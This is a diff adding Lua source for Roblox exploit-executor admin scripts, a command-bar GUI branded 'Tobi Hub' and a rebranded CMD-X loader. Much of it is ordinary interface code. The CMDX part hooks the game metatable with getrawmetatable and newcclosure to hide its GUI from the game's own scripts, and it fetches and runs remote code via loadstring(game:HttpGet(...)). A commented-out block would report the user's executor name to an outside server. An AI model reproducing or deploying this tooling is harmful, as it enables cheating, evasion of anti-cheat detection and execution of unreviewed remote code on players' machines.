+	 local tweenInfo = TweenInfo.new(duration, Enum.EasingStyle[style], Enum.EasingDirection[direction])
+	 local tween = TweenService:Create(obj, tweenInfo, goal)
+	 tween:Play()
+	 return tween
+ end
+ gui.mouseIn = function(guiObject, range)
+	 local pos1, pos2 = guiObject.AbsolutePosition, guiObject.AbsolutePosition + guiObject.AbsoluteSize
+	 local mX, mY = mouse.X, mouse.Y
+	 if mX > pos1.X-range and mX < pos2.X+range and mY > pos1.Y-range and mY < pos2.Y+range then
+		 return true
+	 end
+	 return false
+ end
+ gui.resizeable = function(ui, min, max)
+	 local rgui = resizeFrame:Clone()
+	 rgui.Parent = ui
+	 
+	 local mode
+	 local UIPos
+	 local lastSize
+	 local lastPos = Vector2.new()
+	 
+	 local function update(delta)
+		 local xy = resizeXY[(mode and mode.Name) or '']
+		 if not mode or not xy then return end
+		 local delta = (delta * xy[1]) or Vector2.new()
+		 local newSize = Vector2.new(lastSize.X + delta.X, lastSize.Y + delta.Y)
+		 newSize = Vector2.new(
+			 math.clamp(newSize.X, min.X, max.X),
+			 math.clamp(newSize.Y, min.Y, max.Y)
+		 )
+		 ui.Size = UDim2.new(0, newSize.X, 0, newSize.Y)
+		 ui.Position = UDim2.new(
+			 UIPos.X.Scale, 
+			 UIPos.X.Offset + (-(newSize.X - lastSize.X) * xy[2]).X, 
+			 UIPos.Y.Scale, 
+			 UIPos.Y.Offset + (delta * xy[2]).Y
+		 )
+	 end
+	 
+	 mouse.Move:Connect(function()
+		 update(Vector2.new(mouse.X, mouse.Y) - lastPos)
+	 end)
+	 
+	 for _, button in pairs(rgui:GetChildren()) do
+		 local isIn = false
+		 button.InputBegan:Connect(function(input)
+			 if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+				 mode = button
+				 lastPos = Vector2.new(mouse.X, mouse.Y)
+				 lastSize = ui.AbsoluteSize
+				 UIPos = ui.Position
+			 end
+		 end)
+		 button.InputEnded:Connect(function(input)
+			 if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+				 mode = nil
+			 end
+		 end)
+		 button.MouseEnter:Connect(function()
+			 mouse.Icon = resizeXY[button.Name][3]
+		 end)
+		 button.MouseLeave:Connect(function()
+			 if mouse.Icon == resizeXY[button.Name][3] then
+				 mouse.Icon = ""
+			 end
+		 end)
+	 end
+ end
+ gui.draggable = function(ui, dragui)
+	 if not dragui then dragui = ui end
+	 local UserInputService = game:GetService("UserInputService")
+	 
+	 local dragging
+	 local dragInput
+	 local dragStart
+	 local startPos
+	 
+	 local function update(input)
+		 local delta = input.Position - dragStart
+		 ui.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+	 end
+	 
+	 dragui.InputBegan:Connect(function(input)
+		 if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			 dragging = true
+			 dragStart = input.Position
+			 startPos = ui.Position
+			 
+			 input.Changed:Connect(function()
+				 if input.UserInputState == Enum.UserInputState.End then
+					 dragging = false
+				 end
+			 end)
+		 end
+	 end)
+	 
+	 dragui.InputChanged:Connect(function(input)
+		 if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+			 dragInput = input
+		 end
+	 end)
+	 
+	 UserInputService.InputChanged:Connect(function(input)
+		 if input == dragInput and dragging then
+			 update(input)
+		 end
+	 end)
+ end
+ gui.menuify = function(menu)
+	 local exit = menu:FindFirstChild("Exit", true)
+	 local mini = menu:FindFirstChild("Minimize", true)
+	 local minimized = false
+	 local sizeX, sizeY = Instance.new("IntValue", menu), Instance.new("IntValue", menu)
+	 mini.MouseButton1Click:Connect(function()
+		 minimized = not minimized
+		 if minimized then
+			 sizeX.Value = menu.Size.X.Offset
+			 sizeY.Value = menu.Size.Y.Offset
+			 gui.tween(menu, "Quart", "Out", 0.5, {Size = UDim2.new(0, 283, 0, 25)})
+		 else
+			 gui.tween(menu, "Quart", "Out", 0.5, {Size = UDim2.new(0, sizeX.Value, 0, sizeY.Value)})
+		 end
+	 end)
+	 exit.MouseButton1Click:Connect(function()
+		 menu.Visible = false
+	 end)
+	 gui.draggable(menu, menu.Topbar)
+	 menu.Visible = false
+ end
+
+
+ gui.loadCommands = function()
+	for i, v in pairs(cmdAutofill:GetChildren()) do
+		if v.Name ~= "UIListLayout" then
+			Destroy(v)
+		end
+	end
+	local last = nil
+	local i = 0
+	for name, tbl in pairs(Commands) do
+		local info = tbl[2]
+		local btn = cmdExample:Clone()
+		btn.Parent = cmdAutofill
+		btn.Name = name
+		btn.Input.Text = info[1]
+		i = i + 1
+		
+		local size = btn.Size
+		btn.Size = UDim2.new(0, 0, 0, 25)
+		btn.Size = size
+	end
+end
+
+	 gui.loadCommands()
+  for i, v in ipairs(cmdAutofill:GetChildren()) do
+		 if v:IsA("Frame") then
+			 v.Visible = false
+		 end
+	 end
+ gui.barSelect = function(speed)
+	 centerBar.Visible = true
+	 gui.tween(centerBar, "Sine", "Out", speed or 0.25, {Size = UDim2.new(0, 250, 1, 15)})
+	 gui.tween(leftFill, "Quad", "Out", speed or 0.3, {Position = UDim2.new(0, 0, 0.5, 0)})
+	 gui.tween(rightFill, "Quad", "Out", speed or 0.3, {Position = UDim2.new(1, 0, 0.5, 0)})
+ end
+ gui.barDeselect = function(speed)
+	 gui.tween(centerBar, "Sine", "Out", speed or 0.25, {Size = UDim2.new(0, 250, 0, 0)})
+	 gui.tween(leftFill, "Sine", "In", speed or 0.3, {Position = UDim2.new(-0.5, 100, 0.5, 0)})
+	 gui.tween(rightFill, "Sine", "In", speed or 0.3, {Position = UDim2.new(1.5, -100, 0.5, 0)})
+	 for i, v in ipairs(cmdAutofill:GetChildren()) do
+		 if v:IsA("Frame") then
+			 wrap(function()
+				 wait(math.random(1, 200)/2000)
+				 gui.tween(v, "Back", "In", 0.35, {Size = UDim2.new(0, 0, 0, 25)})
+			 end)
+		 end
+	end
+ end
+
+ -- [[ AUTOFILL SEARCHER ]] --
+ gui.searchCommands = function()
+	local str = (cmdInput.Text:gsub(";", "")):lower()
+	local index = 0
+	local lastFrame
+	for _, v in ipairs(cmdAutofill:GetChildren()) do
+		if v:IsA("Frame") and index < 5 then
+			local cmd = Commands[v.Name]
+			local name = cmd and cmd[2][1] or ""
+			v.Input.Text = str ~= "" and v.Name:find(str) == 1 and v.Name or name
+			v.Visible = str == "" or v.Name:find(str)
+			if v.Visible then
+				index = index + 1
+				local n = math.sqrt(index) * 125
+				local yPos = (index - 1) * 28
+				local newPos = UDim2.new(0.5, 0, 0, yPos)
+				gui.tween(v, "Quint", "Out", 0.3, {
+					Size = UDim2.new(0.5, n, 0, 25),
+					Position = lastFrame and newPos or UDim2.new(0.5, 0, 0, yPos),
+				})
+				lastFrame = v
+			end
+		end
+	end
+end
+
+ --[[ GUI FUNCTIONALITY ]]--
+
+-- [[ OPEN THE COMMAND BAR ]] -- 
+ mouse.KeyDown:Connect(function(k)
+	 if k:lower() == opt.prefix then
+		 gui.barSelect()
+		 cmdInput.Text = ''
+		 cmdInput:CaptureFocus()
+				 wait(0.00005)
+							 cmdInput.Text = ''
+	 end
+ end)
+
+ -- [[ CLOSE THE COMMAND BAR ]] -- 
+ cmdInput.FocusLost:Connect(function(enterPressed)
+	 if enterPressed then
+		 wrap(function()
+			 lib.parseCommand(opt.prefix .. cmdInput.Text)
+		 end)
+	 end
+	 gui.barDeselect()
+	 end)
+ 
+ cmdInput.Changed:Connect(function(p)
+	 if p ~= "Text" then return end
+	 gui.searchCommands()
+ end)
+ 
+ gui.barDeselect(0)
+ cmdBar.Visible = true
+ gui.menuify(chatLogsFrame)
+ gui.menuify(commandsFrame)
+ 
+ -- [[ GUI RESIZE FUNCTION ]] -- 
+
+-- table.find({Enum.Platform.IOS, Enum.Platform.Android}, game:GetService("UserInputService"):GetPlatform()) | searches if the player is on mobile.
+ if table.find({Enum.Platform.IOS, Enum.Platform.Android}, game:GetService("UserInputService"):GetPlatform()) then 
+ else
+ gui.resizeable(chatLogsFrame, Vector2.new(173,58), Vector2.new(1000,1000))
+ gui.resizeable(commandsFrame, Vector2.new(184,84), Vector2.new(1000,1000))
+ end
+ 
+ -- [[ CMDS COMMANDS SEARCH FUNCTION ]] --
+ commandsFilter.Changed:Connect(function(p)
+	 if p ~= "Text" then return end
+	 for i, v in pairs(commandsList:GetChildren()) do
+		 if v:IsA("TextLabel") then
+			 if v.Name:find(commandsFilter.Text:lower()) and v.Name:find(commandsFilter.Text:lower()) <= 2 then
+				 v.Visible = true
+			 else
+				 v.Visible = false
+			 end
+		 end
+	 end
+ end)
+ 
+ -- [[ CHAT TO USE COMMANDS ]] --
+ local function bindToChat(plr, msg)
+	 local chatMsg = chatExample:Clone()
+	 for i, v in pairs(chatLogs:GetChildren()) do
+		 if v:IsA("TextLabel") then
+			 v.LayoutOrder = v.LayoutOrder + 1
+		 end
+	 end
+	 chatMsg.Parent = chatLogs
+	 chatMsg.Text = ("[%s]: %s"):format(plr.Name, msg)
+	 
+	 local txtSize = gui.txtSize(chatMsg, chatMsg.AbsoluteSize.X, 100)
+	 chatMsg.Size = UDim2.new(1, -5, 0, txtSize.Y)
+ end
+ 
+ for i, plr in pairs(Players:GetPlayers()) do
+	 plr.Chatted:Connect(function(msg)
+		 bindToChat(plr, msg)
+	 end)
+ end
+ Players.PlayerAdded:Connect(function(plr)
+	 plr.Chatted:Connect(function(msg)
+		 bindToChat(plr, msg)
+	 end)
+ end)
+ 
+ mouse.Move:Connect(function()
+	 description.Position = UDim2.new(0, mouse.X, 0, mouse.Y)
+	 local size = gui.txtSize(description, 200, 100)
+	 description.Size = UDim2.new(0, size.X, 0, size.Y)
+ end)
+ 
+ RunService.Stepped:Connect(function()
+	 chatLogs.CanvasSize = UDim2.new(0, 0, 0, chatLogs.UIListLayout.AbsoluteContentSize.Y)
+	 commandsList.CanvasSize = UDim2.new(0, 0, 0, commandsList.UIListLayout.AbsoluteContentSize.Y)
+ end)
+ 
+ -- never used this lol
+ function Destroy(guiObject)
+	 if not pcall(function()guiObject.Parent = game:GetService("CoreGui")end) then
+		 guiObject.Parent = nil
+	 end
+ end
+ 
+ wait(0.2)
+ 
+ -- [[ COMMAND BAR BUTTON ]] --
+ local ScreenGui = Instance.new("ScreenGui")
+ local TextClickButton = Instance.new("TextButton")
+ local UICorner = Instance.new("UICorner")
+ 
+ ScreenGui.Parent = game.CoreGui
+ ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+ ScreenGui.ResetOnSpawn = true
+ 
+ TextClickButton.Name = "NamelessAdminButton"
+ TextClickButton.Parent = ScreenGui
+ TextClickButton.BackgroundColor3 = Color3.fromRGB(4, 4, 4)
+ TextClickButton.BackgroundTransparency = 1.000
+ TextClickButton.Position = UDim2.new(0.418, 0,0, 0)
+ TextClickButton.Size = UDim2.new(0, 2, 0, 33)
+ TextClickButton.Font = Enum.Font.SourceSansBold
+ TextClickButton.Text = "Tobi Hub " .. currentversion .. ""
+ TextClickButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+ TextClickButton.TextSize = 20.000
+ TextClickButton.TextWrapped = true
+ 
+ UICorner.CornerRadius = UDim.new(1, 0)
+ UICorner.Parent = TextClickButton
+ 
+ local function PZORYLB_fake_script() -- TextClickButton.LocalScript 
+	 local script = Instance.new('LocalScript', TextClickButton)
+	 textclickbutton = script.Parent
+	 textclickbutton.Size = UDim2.new(0, 2,0, 33)
+	 textclickbutton.BackgroundTransparency = 0.14
+	 textclickbutton:TweenSize(UDim2.new(0, 251,0, 33), "Out", "Quint",1,true)
+	 wait(2)
+	 textclickbutton:TweenSize(UDim2.new(0, 32, 0, 33), "Out", "Quint",1,true)
+	 textclickbutton:TweenPosition(UDim2.new(0.48909232, 0, 0, 0), "Out", "Quint",1,true)
+	 wait(0.4)
+	 textclickbutton.Text = "NA"
+	 textclickbutton.Active = true
+ gui.draggable(textclickbutton)
+ end
+ coroutine.wrap(PZORYLB_fake_script)()
+ 
+ TextClickButton.MouseButton1Click:Connect(function()
+	 gui.barSelect()
+		 cmdInput.Text = ''
+		 cmdInput:CaptureFocus()
+ end)
+
+ --[[
+	End of the source code.
+	Join the discord for updates or give command ideas, that could be added.
+	https://discord.gg/ACk4JyVJ6x
+--]]
+
+]====],
+    CMDX = [====[
+---------------------------------------|
+while not game:IsLoaded() or not game:GetService("CoreGui") or not game:GetService("Players").LocalPlayer or not game:GetService("Players").LocalPlayer.PlayerGui do wait() end
+-- Constraints: -----------------------|
+local ver = "1.9.9f"
+local cordCode = "https://discord.gg/JyzvQ6zdfg"
+---------------------------------------|
+Parents = {[1] = game:GetService("CoreGui"):FindFirstChild("RobloxGui"), [2] = game:GetService("CoreGui"), [3] = game:GetService("Players").LocalPlayer.PlayerGui}
+if Parents[1] then
+	getParent = Parents[1]
+else
+	getParent = Parents[2]
+end
+if PROTOSMASHER_LOADED and get_hidden_gui then getParent = get_hidden_gui() end
+
+local firetouchinterest = firetouchinterest or fake_touch or nil
+
+for _, v in pairs(Parents[1]:GetDescendants()) do
+	if v.Name == "holder" then 
+		v.Parent:Destroy() 
+	end
+end
+for _, v in pairs(Parents[2]:GetDescendants()) do
+	if v.Name == "holder" then 
+		v.Parent:Destroy() 
+	end
+end
+
+Unnamed = Instance.new("ScreenGui", getParent)
+Unnamed.Name = "Unnamed"
+Unnamed.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+Unnamed.ResetOnSpawn = false
+Unnamed.DisplayOrder = 2147483647
+if not syn then syn = {} end
+if not syn.queue_on_teleport then syn.queue_on_teleport = queue_on_teleport end
+if not is_sirhurt_closure and syn.protect_gui then syn.protect_gui(Unnamed) end
+
+sgui = Instance.new("ScreenGui", Unnamed)
+sgui.IgnoreGuiInset = true
+local function Draw(positionsent, line, thickness)
+	local positions = {
+		[1] = positionsent and positionsent[1] and UDim2.new(0, positionsent[1].X, 0, positionsent[1].Y) or UDim2.new(0, 0, 0, 0),
+		[2] = positionsent and positionsent[2] and UDim2.new(0, positionsent[2].X, 0, positionsent[2].Y) or UDim2.new(0, 0, 0, 0)
+	}
+	local distances = {
+		X = positions[2].X.Offset - positions[1].X.Offset,
+		Y = positions[2].Y.Offset - positions[1].Y.Offset
+	}
+	local distance = (distances.X ^ 2 + distances.Y ^ 2) ^ .5
+	local angle = math.atan2(distances.Y, distances.X)
+	line.Size = UDim2.new(0, distance, 0, thickness)
+	local center = Vector2.new(
+		(positions[1].X.Offset + positions[2].X.Offset) / 2,
+		(positions[1].Y.Offset + positions[2].Y.Offset) / 2
+	)
+	line.Position = UDim2.new(0, center.X - distance / 2, 0, center.Y - thickness / 2)
+	line.Rotation = math.deg(angle)
+	line.BorderSizePixel = 0
+	return line
+end
+
+oldDrawing = Drawing
+newDrawing = {new = function(DrawingType)
+	if DrawingType == "Line" then 
+		local line = {}
+		local line_object = Instance.new("Frame", sgui)
+		line_object.ZIndex = 3000
+		return setmetatable({},{
+			__index = function(self,key)
+				if key == "Remove" then
+					line_object:Destroy()
+					return function() end
+				end
+			end,
+			__newindex = function(self,key,value)
+				local thickness = 1
+				if key == "Visible" then
+					line_object.Visible = value
+				elseif key == "From" or key == "To" then
+					line[key] = value
+				elseif key == "Thickness" then
+					thickness = value
+				end
+				Draw({line.From, line.To}, line_object, thickness * 2)
+			end
+		})
+	elseif DrawingType == "Circle" then
+		local circle = {}
+		local circle_object = Instance.new("Frame",Parent)
+		circle_object.BorderSizePixel = 0
+		circle_object.AnchorPoint = Vector2.new(0.5, 0.5)
+		Instance.new("UICorner",circle_object).CornerRadius = UDim.new(1,0)
+		return setmetatable({},{
+			__index = function(self,key)
+				if key == "Remove" then
+					return function() circle_object:Destroy() end
+				end
+			end,
+			__newindex = function(self,key,value)
+				if key == "Visible" then
+					circle_object.Visible = value
+				elseif key == "Color" then
+					circle_object.BackgroundColor3 = value
+				elseif key == "Position" then
+					circle_object.Position = UDim2.new(0, value.X, 0, value.Y)
+				elseif key == "Radius" then
+					circle_object.Size = UDim2.new(0, value * 2, 0, value * 2)
+				end
+			end
+		})
+	elseif DrawingType == "Text" then
+		local text = {}
+		local text_object = Instance.new("TextLabel",Parent)
+		text_object.BorderSizePixel = 0
+		text_object.AnchorPoint = Vector2.new(0.5, 0.5)
+		return setmetatable({},{
+			__index = function(self,key)
+				if key == "Remove" then
+					return function() text_object:Destroy() end
+				end
+			end,
+			__newindex = function(self,key,value)
+				if key == "Visible" then
+					text_object.Visible = value
+				elseif key == "Color" then
+					text_object.TextColor3 = value
+				elseif key == "Position" then
+					text_object.Position = UDim2.new(0,value.X,0,value.Y)
+				elseif key == "Size" then
+					text_object.TextSize = value
+				elseif key == "Text" then
+					text_object.Text = value
+				end
+			end
+		})
+	elseif DrawingType == "Square" then
+		local box = {}
+		local box_object = Instance.new("Frame",Parent)
+		box_object.BorderSizePixel = 0
+		box_object.AnchorPoint = Vector2.new(0.5, 0.5)
+		return setmetatable({},{
+			__index = function(self,key)
+				if key == "Remove" then
+					return function() box_object:Destroy() end
+				end
+			end,
+			__newindex = function(self,key,value)
+				if key == "Visible" then
+					box_object.Visible = value
+				elseif key == "Color" then
+						box_object.BackgroundColor3 = value
+				elseif key == "Position" then
+					box_object.Position = UDim2.new(0,value.X,0,value.Y)
+				elseif key == "Size" then
+					box_object.Size = UDim2.new(0,value.X,0,value.Y)
+				end
+			end
+		})
+	end
+end}
+Drawing = Drawing or newDrawing
+if drawingtype == "new" then
+	if Drawing then
+		setreadonly(Drawing, false)
+	end
+	Drawing = newDrawing
+	setreadonly(Drawing, true)
+end
+
+local mt = getrawmetatable(game)
+local oldindex = mt.__index
+setreadonly(mt, false)
+mt.__index = newcclosure(function(self,...)
+	local args = {...}
+	if not checkcaller() and self == getParent and args[1] == Unnamed.Name then
+		return nil
+	end
+	return oldindex(self,...)
+end)
+setreadonly(mt, true)
+
+_G.Unnamed = Unnamed
+_G.dontTween = false
+_G.dragVars = {}
+_G.connections = {}
+
+function createDrag(object)
+	_G.dragVars[object] = {}
+	object.MouseEnter:Connect(function()
+		_G.dragVars[object].checkMouse = true
+		_G.dragVars[object].mdwn = object.InputBegan:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseButton1 then
+				_G.dragVars[object].startpos = object.Position
+				_G.dragVars[object].startdrag = input.Position
+				_G.dragVars[object].mouseDown = true
+				_G.dragVars[object].mou = input
+				_G.dragVars[object].mloo = game:GetService("RunService").RenderStepped:Connect(function()
+					if _G.dragVars[object].mouseDown then
+						_G.dragVars[object].delta = _G.dragVars[object].mou.Position - _G.dragVars[object].startdrag
+						object.Position = UDim2.new(_G.dragVars[object].startpos.X.Scale, _G.dragVars[object].startpos.X.Offset + _G.dragVars[object].delta.X, _G.dragVars[object].startpos.Y.Scale, _G.dragVars[object].startpos.Y.Offset + _G.dragVars[object].delta.Y)
+					end
+				end)
+			end
+		end) 
+		_G.dragVars[object].mmoved = object.InputChanged:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseMovement then
+				_G.dragVars[object].mou = input
+			end
+		end) 
+		object.InputEnded:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseButton1 then
+				_G.dragVars[object].mouseDown = false
+				_G.dragVars[object].mmoved:Disconnect()
+				if _G.dragVars[object].mloo then _G.dragVars[object].mloo:Disconnect() end
+			end    
+		end)
+	end)
+	object.MouseLeave:Connect(function()
+		if _G.dragVars[object].mdwn then
+			_G.dragVars[object].mdwn:Disconnect()
+		end
+	end)
+end
+
+function Stand(Text1,Text2,Text3,Text4,Text5,Text6,Btn)
+	if game:GetService("UserInputService").VREnabled then 
+		RunDude = true
+		return 
+	end
+	RunDude = false
+	LoadingFrame = Instance.new("Frame", getParent)
+	RandomReason = Instance.new("TextLabel", getParent)
+	RunQuestion = Instance.new("TextLabel", getParent)
+	Executors = Instance.new("TextLabel", getParent)
+	Paid = Instance.new("TextLabel", getParent)
+	Free = Instance.new("TextLabel", getParent)
+	Help = Instance.new("TextLabel", getParent)
+	HmmButton = Instance.new("TextButton", getParent)
+
+	LoadingFrame.Name = "LoadingFrame"
+	LoadingFrame.Parent = Unnamed
+	LoadingFrame.BackgroundColor3 = Color3.fromRGB(59, 59, 59)
+	LoadingFrame.BackgroundTransparency = 0.100
+	LoadingFrame.Position = UDim2.new(-9.31322575e-10, 0, -0.101388887, 0)
+	LoadingFrame.Size = UDim2.new(1, 0, 1.20000005, 0)
+
+	RandomReason.Name = "Random/Reason"
+	RandomReason.Parent = LoadingFrame
+	RandomReason.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	RandomReason.BackgroundTransparency = 1.000
+	RandomReason.Position = UDim2.new(0.489562511, 0, 0.335111082, 0)
+	RandomReason.Size = UDim2.new(0.0199999996, 0, 0.0500000007, 0)
+	RandomReason.Font = Enum.Font.GothamBold
+	RandomReason.Text = Text1
+	RandomReason.TextColor3 = Color3.fromRGB(255, 255, 255)
+	RandomReason.TextSize = 50.000
+
+	RunQuestion.Name = "RunQuestion"
+	RunQuestion.Parent = LoadingFrame
+	RunQuestion.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	RunQuestion.BackgroundTransparency = 1.000
+	RunQuestion.Position = UDim2.new(0.489562511, 0, 0.383953691, 0)
+	RunQuestion.Size = UDim2.new(0.0199999996, 0, 0.0500000007, 0)
+	RunQuestion.Font = Enum.Font.GothamBold
+	RunQuestion.Text = Text2
+	RunQuestion.TextColor3 = Color3.fromRGB(255, 255, 255)
+	RunQuestion.TextSize = 25.000
+
+	Executors.Name = "Executors"
+	Executors.Parent = LoadingFrame
+	Executors.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	Executors.BackgroundTransparency = 1.000
+	Executors.Position = UDim2.new(0.492968768, 0, 0.474129587, 0)
+	Executors.Size = UDim2.new(0.0130000003, 0, 0.0500000007, 0)
+	Executors.Font = Enum.Font.GothamBold
+	Executors.Text = Text3
+	Executors.TextColor3 = Color3.fromRGB(255, 255, 255)
+	Executors.TextSize = 20.000
+
+	Paid.Name = "Paid"
+	Paid.Parent = LoadingFrame
+	Paid.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	Paid.BackgroundTransparency = 1.000
+	Paid.Position = UDim2.new(0.492968738, 0, 0.496083349, 0)
+	Paid.Size = UDim2.new(0.0130000003, 0, 0.0500000007, 0)
+	Paid.Font = Enum.Font.GothamBold
+	Paid.Text = Text4
+	Paid.TextColor3 = Color3.fromRGB(255, 255, 255)
+	Paid.TextSize = 17.000
+
+	Help.Name = "Help"
+	Help.Parent = LoadingFrame
+	Help.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	Help.BackgroundTransparency = 1.000
+	Help.Position = UDim2.new(0.492968738, 0, 0.66259259, 0)
+	Help.Size = UDim2.new(0.0130000003, 0, 0.0500000007, 0)
+	Help.Font = Enum.Font.GothamBold
+	Help.Text = "Need help? "..cordCode
+	Help.TextColor3 = Color3.fromRGB(255, 255, 255)
+	Help.TextSize = 20.000
+
+	HmmButton.Name = "HmmButton"
+	HmmButton.Parent = LoadingFrame
+	HmmButton.BackgroundColor3 = Color3.fromRGB(93, 93, 93)
+	HmmButton.BackgroundTransparency = 0.700
+	HmmButton.BorderColor3 = Color3.fromRGB(53, 51, 51)
+	HmmButton.BorderSizePixel = 0
+	HmmButton.Position = UDim2.new(0.424718767, 0, 0.582555592, 0)
+	HmmButton.Size = UDim2.new(0.150000006, 0, 0.0500000007, 0)
+	HmmButton.Font = Enum.Font.GothamBold
+	HmmButton.Text = Text6
+	HmmButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+	HmmButton.TextSize = 30.000
+	HmmButton.Visible = Btn
+	HmmButton.MouseButton1Down:Connect(function()
+		LoadingFrame:Destroy()
+		RunDude = true
+	end)
+
+	Free.Name = "Free"
+	Free.Parent = LoadingFrame
+	Free.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	Free.BackgroundTransparency = 1.000
+	Free.Position = UDim2.new(0.492968738, 0, 0.514601827, 0)
+	Free.Size = UDim2.new(0.0130000003, 0, 0.0500000007, 0)
+	Free.Font = Enum.Font.GothamBold
+	Free.Text = Text5
+	Free.TextColor3 = Color3.fromRGB(255, 255, 255)
+	Free.TextSize = 17.000
+end
+
+local cmdp = game:GetService("Players")
+local cmdlp = cmdp.LocalPlayer
+--[[local cg = game:GetService("CoreGui")
+for i,v in pairs(cg:GetChildren()) do
+	if v:IsA("Sound") and v.Volume == 2 and v.Name:sub(16, 16) == "4" then
+		v:Destroy()
+		Stand("Looks like Infinite Yield has something to say.","We have no problem with you using both products","", "We have deleted their text-to-speech message for your convenience","We don't know where such a message is coming from. Please don't show any disrespect to ZWolf or Edge, they had nothing to do with it to my knowledge. -fini","Continue", true)
+		while not RunDude do wait() end
+	end
+end
+local mt = getrawmetatable(game:GetService("CoreGui"))
+local namecall = mt.__namecall
+setreadonly(mt, false)
+mt.__namecall = newcclosure(function(self, ...)
+	if checkcaller() and IY_LOADED and getnamecallmethod() == "Play" and string.sub(tostring(self), 16, 16) == "4" and typeof(self) == "Instance" then
+		Stand("Looks like Infinite Yield has something to say.","We have no problem with you using both products","", "We have deleted their text-to-speech message for your convenience","We don't know where such a message is coming from. Please don't show any disrespect to ZWolf or Edge, they had nothing to do with it to my knowledge. -fini","Continue", true)
+		return nil
+	end
+	return namecall(self, ...)
+end)
+setreadonly(mt, true)--]]
+
+Stand("CMD-X V2 is in development.", "Please join the discord for development updates.", "You can get the discord invite by using the .discord command.", "", "", "Continue", true)
+while not RunDude do wait() end
+
+wait(.5)
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/CMD-X/CMD-X/master/Version.lua",true))()
+if Current and Current.Version ~= ver then
+	Stand("Tobi Hub is not up to par!","Tobi Hub cannot run.","","Your version: "..ver,"Current version: "..Current.Version,"Run Anyway",true)
+	while not RunDude do
+		wait()
+	end
+end
+--local _S__ = ""
+--if identifyexecutor then
+--	_S__ = select(1, identifyexecutor())
+--end
+--if request or syn and syn.request then
+--	local re = request or syn.request
+--	re({
+--		Url = "https://fini.work/experiment",
+--		Method = "POST",
+--		Headers = {
+--			requester = "Client",
+--			ezD = _S__
+--		}
+--	})
+--elseif game.HttpPost then
+--	game:HttpPost("https://fini.work/experiment", "", _S__)
+--end
+if isfile then
+	if not isfile("Tobi-Hub.lua") then
+		Stand("Looks like you're new here!","To view commands, use .commands","You can use different stuff like .hotkeys","","Join the discord if you need any help using the script, false tickets will result in a ban.","Okay",true)
+		repeat wait() until RunDude == true
+	end
+end
+--repeat wait() until RunDude == true
+
+-- Variables: ------------------------|
+local player = cmdlp
+local cmdl = game:GetService("Lighting")
+local cmdrs = game:GetService("ReplicatedStorage")
+local cmdrs2 = game:GetService("RunService")
+local cmdts = game:GetService("TweenService")
+local cmdvu = game:GetService("VirtualUser")
+local cmduis = game:GetService("UserInputService")
+local Mouses = cmdlp:GetMouse()
+cmdm = Mouses
+
+local Devs = {
+	[39081] = "Owner", -- Fini
+	[23899181] = "Owner", -- Pigeon
+	[142804804] = "Dev", -- Adam
+}
+
+DevCords = {
+	"fini.work";
+	--"pigeon";
+	"curvn."
+}
+
+local Donors = {
+	[27857816] = "1",
+	[1593530598] = "1",
+	[1210065667] = "1",
+	[1675012876] = "1",
+	[601259819] = "1",
+	[1705160893] = "1",
+	[721317702] = "1",
+	[381299060] = "1",
+	[62254438] = "1",
+	[80660070] = "1",
+	[68822680] = "1",
+	[143626710] = "1",
+	[38027403] = "1",
+	[13913098] = "1",
+	[64101399] = "1",
+	[24308208] = "1",
+	[1132193781] = "1",
+	[50296684] = "1",
+	[541776532] = "1",
+	[366030180] = "1",
+	[381515262] = "1",
+	[101164614] = "1",
+
+	[1401506430] = "2",
+	[676116823] = "2",
+	[869278474] = "2",
+	[1837905336] = "2",
+	[102584667] = "2",
+	[1608042178] = "2",
+	[76075913] = "2",
+	[77464736] = "2",
+	[199876604] = "2",
+	[901149570] = "2",
+	[52286515] = "2",
+	[8826296] = "2",
+	
+	[908657] = "Custom1",
+	[376132] = "Custom3",
+	[1406394712] = "Custom4",
+	[89579038] = "Custom5", -- top donor {$200}
+	[18923632] = "Custom6",
+	[272502925] = "Custom7",
+	[453568] = "Custom8",
+	[432122324] = "Custom9",
+}
+
+local Tier = {
+	["1"] = {
+		Tag = "Donor of Tobi Hub",
+		Color = Color3.fromRGB(255,70,70),
+		SCHAT = "DONOR"
+	},
+	["2"] = {
+		Tag = "Donor of Tobi Hub",
+		Color = Color3.fromRGB(255,215,100),
+		SCHAT = "DONOR"
+	},
+	["Custom1"] = {
+		Tag = "cr",
+		Color = Color3.fromRGB(209,156,240),
+		SCHAT = "CR"
+	},
+	["Custom2"] = {
+		Tag = "Infernal",
+		Color = Color3.fromRGB(170, 1, 20),
+		SCHAT = "INFERNAL"
+	},
+	["Custom3"] = {
+		Tag = "The Chosen",
+		Color = Color3.fromRGB(63, 0, 0),
+		SCHAT = "THE CHOSEN"
+	},
+	["Custom4"] = {
+		Tag = "Ex-Top Donor",
+		Color = Color3.fromRGB(255,0,255),
+		SCHAT = "EX-TOP"
+	},
+	["Custom5"] = {
+		Tag = "DuBz_Bubby",
+		Color = "RGBDev",
+		SCHAT = "TOP DONOR"
+	},
+	["Custom6"] = {
+		Tag = "Classy Cute",
+		Color = Color3.fromRGB(252,144,3),
+		SCHAT = "SUGAR DADDY"
+	},
+	["Custom7"] = {
+		Tag = "Duck",
+		Color = Color3.fromRGB(0,255,255),
+		SCHAT = "DUCK",
+	},
+	["Custom8"] = {
+		Tag = "7",
+		Color = Color3.fromRGB(255,0,0),
+		SCHAT = "7"
+	},
